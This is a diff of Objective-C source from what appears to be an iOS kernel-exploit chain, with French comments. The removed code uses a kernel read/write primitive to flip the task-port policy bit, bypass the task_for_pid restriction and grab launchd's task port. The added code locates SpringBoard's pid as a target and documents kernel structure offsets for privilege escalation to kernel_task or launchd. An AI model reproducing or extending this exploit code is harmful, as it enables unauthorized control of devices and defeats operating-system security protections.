@@ -9,6 +9,7 @@
 #import <stdlib.h>
 #import <string.h>
 #import <sys/sysctl.h>
+#import <libproc.h>
 #import <unistd.h>
 #import <fcntl.h>
 #import <errno.h>
@@ -1654,22 +1655,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v129: B1b -- la porte de politique des task ports, cible corrigee.
+    // v130: B1b -- MESURE PURE: le pid de SpringBoard, sans lecture noyau.
     //
-    // v128 a mesure trois choses :
-    //   1. task_for_pid echoue pour TOUS les pid (kr=5), meme le notre -> la
-    //      porte est fermee, et c'est mesure sans aucune ecriture ;
-    //   2. le global de politique est bien a l'adresse de la table amont : la
-    //      valeur brute 0x118835f03c36a22c se decode en 0xfffffff03c36a22c,
-    //      dans la bande de l'image noyau -> plausible ;
-    //   3. BUG CORRIGE ICI : v128 calculait l'adresse du mot avec la valeur
-    //      BRUTE (policy & ~7 = 0x1188...), donc la lecture etait refusee
-    //      (st=-3) et le run s'arretait sans rien ecrire.  Le mot est a
-    //      dec39(policy) & ~7, le bit restant a (policy & 7) * 8.
+    // Le moteur duo (etape 2) a besoin de --rc-target-pid.  On tente d'abord
+    // l'API utilisateur proc_listallpids + proc_name : un seul appel, aucune
+    // lecture kernel, aucun risque pour l'appareil.  Si elle est refusee, on
+    // le dit et on bascule sur le parcours du hash PID (lecture seule).
     //
-    // Ce run lit d'abord le mot, verifie qu'il est lisible, puis pose le bit,
-    // reteste task_for_pid(1), et RESTAURE le mot.  Aucune ecriture si la
-    // lecture du mot echoue.
+    // Le layout de notre hash PID se deduit de notre propre code de chaine
+    // (main.m, chainResolveFull) : le seau contient proc+0x48, donc
+    // proc = link - 0x48 et le pid est a proc+0x60.  La table amont donne
+    // proc_pid_hash_link = 0xa0 : c'est le seul offset a corriger.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1679,109 +1675,45 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 12;
-    const uint64_t kPolicyStatic = UINT64_C(0xfffffff007ee4d88);
-    const uint64_t kVA39 = 0x7FFFFFFFFFULL;
-    const uint64_t kSign39 = 0x4000000000ULL;
-
-    uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
-        uint64_t v = raw & kVA39;
-        if (v & kSign39) v |= ~kVA39;
-        return v;
-    };
+    const int B1B_BUDGET = 4;
 
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
-        KRWInfo info = krw_info();
-        uint64_t slide = info.kernelSlide;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v129 slide=%#llx base=%#llx selfpid=%d",
-            slide, info.kernelBase, getpid()]];
+            @"B1b_SYNC v130 selfpid=%d", getpid()]];
 
-        // ===== S1: temoin, task_for_pid doit echouer =====
-        {
-            mach_port_name_t lt = MACH_PORT_NULL;
-            int tgt = 1;
-            kern_return_t kr = task_for_pid(1, &lt, &tgt);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S1_TFP_BEFORE kr=%d port=%#x", kr, lt]];
-            if (MACH_PORT_VALID(lt)) mach_port_deallocate(mach_task_self(), lt);
-            if (kr == KERN_SUCCESS) {
-                [self writeRunLog:@"S1 task_for_pid(1) reussit deja, rien a ecrire"];
-                escalated = YES;
-                goto b1b_done;
-            }
-        }
+        // ===== S1: proc_listallpids, API utilisateur pure =====
+        int pids[4096];
+        memset(pids, 0, sizeof(pids));
+        int n = proc_listallpids(pids, (int)sizeof(pids));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S1_LISTALLPIDS n=%d", n]];
 
-        // ===== S2: le global, puis le mot a l'adresse DECODEE =====
-        {
-            uint64_t policy = 0;
-            int st = krw_kreadbuf(kPolicyStatic + slide, &policy, sizeof(policy));
-            b1bOps++;
-            uint64_t decoded = dec39(policy);
-            unsigned bitIndex = (unsigned)(policy & 7);
-            uint64_t word = decoded & ~UINT64_C(7);
-            uint64_t policyBit = UINT64_C(1) << (bitIndex * 8U);
-            BOOL plausible = [self chainLooksLikeKernelPointer:decoded] &&
-                (decoded >> 32) >= 0xfffffff0 && (decoded >> 32) <= 0xfffffff7;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S2_POLICY st=%d raw=%#llx decoded=%#llx word=%#llx bitIndex=%u "
-                @"bit=%#llx plausible=%d ops=%d",
-                st, policy, decoded, word, bitIndex, policyBit,
-                plausible ? 1 : 0, b1bOps]];
-            if (st != KRWStatusOK || !plausible) {
-                [self writeRunLog:@"S2 ABORT global peu plausible"];
-                goto b1b_done;
-            }
-
-            uint64_t original = 0;
-            int stw = krw_kreadbuf(word, &original, sizeof(original));
-            b1bOps++;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S2_WORD st=%d word=%#llx original=%#llx bitSet=%d ops=%d",
-                stw, word, original, (original & policyBit) ? 1 : 0, b1bOps]];
-            if (stw != KRWStatusOK) {
-                [self writeRunLog:@"S2 ABORT mot illisible, aucune ecriture"];
-                goto b1b_done;
-            }
-
-            if (original & policyBit) {
-                [self writeRunLog:@"S3 bit deja pose: porte deja desactivee"];
-            } else {
-                uint64_t bypassed = original | policyBit;
-                int w1 = krw_kwrite64_f2b(word, bypassed);
-                b1bOps++;
-                uint64_t rb = 0;
-                krw_kreadbuf(word, &rb, sizeof(rb));
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_W ws=%d bypassed=%#llx rb=%#llx rbOK=%d ops=%d",
-                    w1, bypassed, rb, (rb == bypassed) ? 1 : 0, b1bOps]];
-            }
-
-            // ===== S3: le test, puis la restauration =====
-            {
-                mach_port_name_t lt = MACH_PORT_NULL;
-                int tgt = 1;
-                kern_return_t kr = task_for_pid(1, &lt, &tgt);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_TFP_AFTER kr=%d port=%#x target=%d", kr, lt, tgt]];
-                if (kr == KERN_SUCCESS && MACH_PORT_VALID(lt)) {
-                    escalated = YES;
+        if (n > 0) {
+            int found = 0;
+            int logged = 0;
+            for (int i = 0; i < n && i < 4096; i++) {
+                if (pids[i] <= 0) continue;
+                char nm[64];
+                memset(nm, 0, sizeof(nm));
+                int r = proc_name(pids[i], nm, (uint32_t)sizeof(nm));
+                if (r <= 0) continue;
+                if (strstr(nm, "SpringBoard") != NULL) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_SUCCESS port de tache de launchd = %#x", lt]];
+                        @"S1_SPRINGBOARD pid=%d name=\"%s\"", pids[i], nm]];
+                    found++;
                 }
-                if (MACH_PORT_VALID(lt)) mach_port_deallocate(mach_task_self(), lt);
+                if (logged < 40 && (pids[i] <= 64 || strstr(nm, "Spring") != NULL)) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S1_PROC pid=%d name=\"%s\"", pids[i], nm]];
+                    logged++;
+                }
             }
-
-            int r1 = krw_kwrite64_f2b(word, original);
-            b1bOps++;
-            uint64_t rb2 = 0;
-            krw_kreadbuf(word, &rb2, sizeof(rb2));
-            b1bOps++;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S3_RESTORE ws=%d rb=%#llx rbOK=%d ops=%d",
-                r1, rb2, (rb2 == original) ? 1 : 0, b1bOps]];
+                @"S1_RESULT found=%d logged=%d", found, logged]];
+        } else {
+            [self writeRunLog:@"S1 ABORT proc_listallpids refuse, "
+                              @"il faudra parcourir le hash PID"];
         }
 
     b1b_done:;
@@ -1789,8 +1721,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v129: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d escalated=%d",
-        ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps, escalated ? 1 : 0]];
+        @"B1b v130: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
